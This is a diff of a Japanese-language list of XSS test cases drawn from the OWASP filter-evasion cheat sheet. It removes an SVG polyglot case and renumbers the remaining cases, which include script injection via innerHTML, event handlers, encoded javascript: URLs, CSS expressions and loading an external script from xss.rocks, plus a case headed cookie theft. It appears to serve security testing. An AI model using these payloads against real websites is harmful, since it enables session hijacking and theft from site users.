@@ -2,16 +2,8 @@
 
 参考: https://cheatsheetseries.owasp.org/cheatsheets/XSS_Filter_Evasion_Cheat_Sheet.html
 
-## テストケース1: SVGを使用したXSS
 
-```javascript
-javascript:/*--></title></style></textarea></script></xmp>
-<svg/onload='+/"`/+/onmouseover=1/+/[*/[]/+alert(42);//'>
-```
-
-対策: nonceの設定で防御可能
-
-## テストケース2: リンクを使用したCookie窃取
+## テストケース1: リンクを使用したCookie窃取
 
 ```javascript
 let link = document.createElement('a');
@@ -25,7 +17,7 @@ document.body.appendChild(link);
 
 対策: CookieをJavaScriptからアクセス不可に設定
 
-## テストケース3: innerHTML経由のスクリプト注入
+## テストケース2: innerHTML経由のスクリプト注入
 
 ```javascript
 var div = document.createElement('div');
@@ -33,7 +25,7 @@ div.innerHTML = '<IMG """><SCRIPT>alert("XSS")</SCRIPT>"\\>';
 document.body.appendChild(div);
 ```
 
-## テストケース4: 要素の属性を利用したXSS
+## テストケース3: 要素の属性を利用したXSS
 
 ```javascript
 // リンクによるJavaScript実行
@@ -60,7 +52,7 @@ img3.setAttribute('onmouseover', "alert('xxs')");
 document.body.appendChild(img3);
 ```
 
-## テストケース5: onerrorイベントを利用したXSS
+## テストケース4: onerrorイベントを利用したXSS
 
 ```javascript
 // onerrorでのalert
@@ -76,7 +68,7 @@ img2.setAttribute('onerror', "&#0000106&#0000097&#0000118&#0000097&#0000115&#000
 document.body.appendChild(img2);
 ```
 
-## テストケース6: URLエンコーディングを利用したXSS
+## テストケース5: URLエンコーディングを利用したXSS
 
 ```javascript
 // 通常のJavaScript URL
@@ -116,7 +108,7 @@ link6.innerText = "Click Me";
 document.body.appendChild(link6);
 ```
 
-## テストケース7: 外部スクリプト読み込み
+## テストケース6: 外部スクリプト読み込み
 
 ```javascript
 var script = document.createElement('script');
@@ -124,7 +116,7 @@ script.src = "http://xss.rocks/xss.js";
 document.body.appendChild(script);
 ```
 
-## テストケース8: onload属性を利用したXSS
+## テストケース7: onload属性を利用したXSS
 
 ```javascript
 var body = document.createElement('body');
@@ -132,7 +124,7 @@ body.setAttribute('onload', 'alert("XSS")');
 document.documentElement.appendChild(body);
 ```
 
-## テストケース9: URLパラメータを利用したXSS
+## テストケース8: URLパラメータを利用したXSS
 
 ```javascript
 var script = document.createElement('script');
@@ -140,19 +132,19 @@ script.src = '<[http://xss.rocks/xss.js?<](http://xss.rocks/xss.js?%3C)>' + ' B 
 document.body.appendChild(script);
 ```
 
-## テストケース10: eval関数を利用したXSS
+## テストケース9: eval関数を利用したXSS
 
 ```javascript
 eval("\";alert('XSS');//");
 ```
 
-## テストケース11: コンストラクタを利用したXSS
+## テストケース10: コンストラクタを利用したXSS
 
 ```javascript
 Set.constructor`alert\x28document.domain\x29`
 ```
 
-## テストケース12: CSSを利用したXSS
+## テストケース11: CSSを利用したXSS
 
 ```javascript
 var img = document.createElement('img');
@@ -160,7 +152,7 @@ img.setAttribute('style', 'exp/*<A STYLE=\'no\xss:noxss("*//*");xss:ex/XSS//*/*/
 document.body.appendChild(img);
 ```
 
-## テストケース13: 背景画像を利用したXSS
+## テストケース12: 背景画像を利用したXSS
 
 ```javascript
 var style1 = document.createElement('style');
@@ -174,7 +166,7 @@ style2.innerHTML = 'BODY { background: url("<javascript:alert(\'XSS\')>") }';
 document.head.appendChild(style2);
 ```
 
-## テストケース14: ASCIIエンコーディングを利用したXSS
+## テストケース13: ASCIIエンコーディングを利用したXSS
 
 ```javascript
 var script = document.createElement('script');
